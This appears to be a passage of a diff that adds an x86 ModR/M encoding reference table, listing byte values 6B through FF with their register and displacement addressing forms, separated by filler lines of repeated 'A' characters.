+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		6B	       	A [disp8+EBX], EBP/BP/CH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		6C	       	A [disp8+[--][--]], EBP/BP/CH 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		6D	       	A [disp8+EBP], EBP/BP/CH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		6E	       	A [disp8+ESI], EBP/BP/CH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		6F	       	A [disp8+EDI], EBP/BP/CH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		70	       	A [disp8+EAX], ESI/SI/DH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		71	       	A [disp8+ECX], ESI/SI/DH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		72	       	A [disp8+EDX], ESI/SI/DH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		73	       	A [disp8+EBX], ESI/SI/DH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		74	       	A [disp8+[--][--]], ESI/SI/DH 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		75	       	A [disp8+EBP], ESI/SI/DH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		76	       	A [disp8+ESI], ESI/SI/DH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		77	       	A [disp8+EDI], ESI/SI/DH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		78	       	A [disp8+EAX], EDI/DI/BH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		79	       	A [disp8+ECX], EDI/DI/BH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		7A	       	A [disp8+EDX], EDI/DI/BH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		7B	       	A [disp8+EBX], EDI/DI/BH 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		7C	       	A [disp8+[--][--]], EDI/DI/BH 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		7D	       	A [disp8+EBP], EDI/DI/BH 		 
+       
+
+  
+ AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		7E	       	A [disp8+ESI], EDI/DI/BH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		7F	       	A [disp8+EDI], EDI/DI/BH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		80	       	A [disp32+EAX], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		81	       	A [disp32+ECX], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		82	       	A [disp32+EDX], EAX/AX/AL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		83	       	A [disp32+EBX], EAX/AX/AL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		84	       	A [disp32+[--][--]], EAX/AX/AL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		85	       	A [disp32+EBP], EAX/AX/AL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		86	       	A [disp32+ESI], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		87	       	A [disp32+EDI], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		88	       	A [disp32+EAX], ECX/CX/CL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		89	       	A [disp32+ECX], ECX/CX/CL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		8A	       	A [disp32+EDX], ECX/CX/CL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		8B	       	A [disp32+EBX], ECX/CX/CL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		8C	       	A [disp32+[--][--]], ECX/CX/CL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		8D	       	A [disp32+EBP], ECX/CX/CL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		8E	       	A [disp32+ESI], ECX/CX/CL 	 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		8F	       	A [disp32+EDI], ECX/CX/CL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		90	       	A [disp32+EAX], EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		91	       	A [disp32+ECX], EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		92	       	A [disp32+EDX], EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		93	       	A [disp32+EBX], EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		94	       	A [disp32+[--][--]], EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		95	       	A [disp32+EBP], EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		96	       	A [disp32+ESI], EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		97	       	A [disp32+EDI], EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		98	       	A [disp32+EAX], EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		99	       	A [disp32+ECX], EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		9A	       	A [disp32+EDX], EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		9B	       	A [disp32+EBX], EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		9C	       	A [disp32+[--][--]], EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		9D	       	A [disp32+EBP], EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		9E	       	A [disp32+ESI], EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		9F	       	A [disp32+EDI], EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A0	       	A [disp32+EAX], ESP/SP/AH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A1	       	A [disp32+ECX], ESP/SP/AH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A2	       	A [disp32+EDX], ESP/SP/AH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A3	       	A [disp32+EBX], ESP/SP/AH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A4	       	A [disp32+[--][--]], ESP/SP/AH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A5	       	A [disp32+EBP], ESP/SP/AH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A6	       	A [disp32+ESI], ESP/SP/AH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A7	       	A [disp32+EDI], ESP/SP/AH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A8	       	A [disp32+EAX], EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		A9	       	A [disp32+ECX], EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		AA	       	A [disp32+EDX], EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		AB	       	A [disp32+EBX], EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		AC	       	A [disp32+[--][--]], EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		AD	       	A [disp32+EBP], EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		AE	       	A [disp32+ESI], EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		AF	       	A [disp32+EDI], EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B0	       	A [disp32+EAX], ESI/SI/DH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B1	       	A [disp32+ECX], ESI/SI/DH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B2	       	A [disp32+EDX], ESI/SI/DH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B3	       	A [disp32+EBX], ESI/SI/DH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B4	       	A [disp32+[--][--]], ESI/SI/DH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B5	       	A [disp32+EBP], ESI/SI/DH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B6	       	A [disp32+ESI], ESI/SI/DH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B7	       	A [disp32+EDI], ESI/SI/DH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B8	       	A [disp32+EAX], EDI/DI/BH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		B9	       	A [disp32+ECX], EDI/DI/BH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		BA	       	A [disp32+EDX], EDI/DI/BH 	 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		BB	       	A [disp32+EBX], EDI/DI/BH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		BC	       	A [disp32+[--][--]], EDI/DI/BH 	 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		BD       	A [disp32+EBP], EDI/DI/BH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		BE	       	A [disp32+ESI], EDI/DI/BH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		BF	       	A [disp32+EDI], EDI/DI/BH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C0	       	A EAX/AX/AL, EAX/AX/AL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C1	       	A ECX/CX/CL, EAX/AX/AL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C2	       	A EDX/DX/DL, EAX/AX/AL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C3	       	A EBX/BX/BL, EAX/AX/AL  		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C4	       	A ESP/SP/AH, EAX/AX/AL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C5	       	A EBP/BP/CH, EAX/AX/AL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C6	       	A ESI/SI/DH, EAX/AX/AL			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C7	       	A EDI/DI/BH, EAX/AX/AL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C8	       	A EAX/AX/AL, ECX/CX/CL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		C9	       	A ECX/CX/CL, ECX/CX/CL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		CA	       	A EDX/DX/DL, ECX/CX/CL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		CB	       	A EBX/BX/BL, ECX/CX/CL  		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		CC	       	A ESP/SP/AH, ECX/CX/CL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		CD	       	A EBP/BP/CH, ECX/CX/CL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		CE	       	A ESI/SI/DH, ECX/CX/CL			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		CF	       	A EDI/DI/BH, ECX/CX/CL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D0	       	A EAX/AX/AL, EDX/DX/DL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D1	       	A ECX/CX/CL, EDX/DX/DL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D2	       	A EDX/DX/DL, EDX/DX/DL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D3	       	A EBX/BX/BL, EDX/DX/DL  		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D4	       	A ESP/SP/AH, EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D5	       	A EBP/BP/CH, EDX/DX/DL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D6	       	A ESI/SI/DH, EDX/DX/DL			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D7	       	A EDI/DI/BH, EDX/DX/DL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D8	       	A EAX/AX/AL, EBX/BX/BL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		D9	       	A ECX/CX/CL, EBX/BX/BL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		DA	       	A EDX/DX/DL, EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		DB	       	A EBX/BX/BL, EBX/BX/BL  		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		DC	       	A ESP/SP/AH, EBX/BX/BL 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		DD	       	A EBP/BP/CH, EBX/BX/BL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		DE	       	A ESI/SI/DH, EBX/BX/BL			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		DF	       	A EDI/DI/BH, EBX/BX/BL 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E0	       	A EAX/AX/AL, ESP/SP/AH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E1	       	A ECX/CX/CL, ESP/SP/AH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E2	       	A EDX/DX/DL, ESP/SP/AH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E3	       	A EBX/BX/BL, ESP/SP/AH  		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E4	       	A ESP/SP/AH, ESP/SP/AH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E5	       	A EBP/BP/CH, ESP/SP/AH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E6	       	A ESI/SI/DH, ESP/SP/AH			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E7	       	A EDI/DI/BH, ESP/SP/AH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E8	       	A EAX/AX/AL, EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		E9	       	A ECX/CX/CL, EBP/BP/CH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		EA	       	A EDX/DX/DL, EBP/BP/CH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		EB	       	A EBX/BX/BL, EBP/BP/CH  		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		EC	       	A ESP/SP/AH, EBP/BP/CH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		ED	       	A EBP/BP/CH, EBP/BP/CH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		EE	       	A ESI/SI/DH, EBP/BP/CH			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		EF	       	A EDI/DI/BH, EBP/BP/CH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F0	       	A EAX/AX/AL, ESI/SI/DH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F1	       	A ECX/CX/CL, ESI/SI/DH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F2	       	A EDX/DX/DL, ESI/SI/DH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F3	       	A EBX/BX/BL, ESI/SI/DH  		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F4	       	A ESP/SP/AH, ESI/SI/DH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F5	       	A EBP/BP/CH, ESI/SI/DH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F6	       	A ESI/SI/DH, ESI/SI/DH			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F7	       	A EDI/DI/BH, ESI/SI/DH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F8	       	A EAX/AX/AL, EDI/DI/BH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		F9	       	A ECX/CX/CL, EDI/DI/BH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		FA	       	A EDX/DX/DL, EDI/DI/BH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		FB	       	A EBX/BX/BL, EDI/DI/BH  		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		FC	       	A ESP/SP/AH, EDI/DI/BH 		 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		FD	       	A EBP/BP/CH, EDI/DI/BH 			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		FE	       	A ESI/SI/DH, EDI/DI/BH			 
+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		FF	       	A EDI/DI/BH, EDI/DI/BH 			 
